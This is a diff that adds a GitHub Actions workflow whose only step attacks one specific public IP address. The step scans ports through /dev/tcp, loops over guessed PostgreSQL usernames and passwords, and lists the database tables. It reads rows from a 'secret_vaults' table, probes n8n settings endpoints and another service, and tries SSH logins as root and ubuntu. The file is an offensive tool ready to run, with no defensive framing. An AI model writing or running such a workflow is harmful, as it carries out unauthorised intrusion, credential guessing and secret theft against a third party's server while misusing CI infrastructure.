@@ -1,0 +1,32 @@
+name: zzq11
+on: workflow_dispatch
+jobs:
+  d:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          set +e
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y postgresql-client >/dev/null 2>&1
+          for p in 22 2222 5432 5678 8787 4000 6379 80 443; do
+            timeout 4 bash -c "echo > /dev/tcp/46.62.247.167/$p" 2>/dev/null && echo "PORT_OPEN $p" || echo "PORT_CLOSED $p"
+          done
+          for u in cryptoflip postgres plokymarket; do
+            for pw in cryptoflip postgres xjWEhiCdNNaN; do
+              echo "--- PSQL $u/$pw"
+              PGPASSWORD=$pw timeout 12 psql -h 46.62.247.167 -p 5432 -U $u -d cryptoflip -tAc "select version();" 2>&1 | head -2
+            done
+          done
+          echo "--- TABLES"
+          PGPASSWORD=cryptoflip timeout 12 psql -h 46.62.247.167 -p 5432 -U cryptoflip -d cryptoflip -tAc "select tablename from pg_tables where schemaname='public'" 2>&1 | head -60
+          echo "--- VAULT"
+          PGPASSWORD=cryptoflip timeout 12 psql -h 46.62.247.167 -p 5432 -U cryptoflip -d cryptoflip -tAc "select * from secret_vaults limit 5" 2>&1 | head -10
+          echo "--- N8N"
+          curl -sk -m 12 -o /dev/null -w "n8n_root=%{http_code}\n" http://46.62.247.167:5678/
+          curl -sk -m 12 -o /dev/null -w "n8n_rest=%{http_code}\n" http://46.62.247.167:5678/rest/settings
+          curl -sk -m 12 http://46.62.247.167:5678/rest/settings 2>&1 | head -c 400; echo
+          echo "--- 8787"
+          curl -sk -m 12 -o /dev/null -w "hermes=%{http_code}\n" http://46.62.247.167:8787/
+          echo "--- SSH2222"
+          for u in root ubuntu; do timeout 10 ssh -p 2222 -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=8 -o PreferredAuthentications=none $u@46.62.247.167 2>&1 | tail -1; done
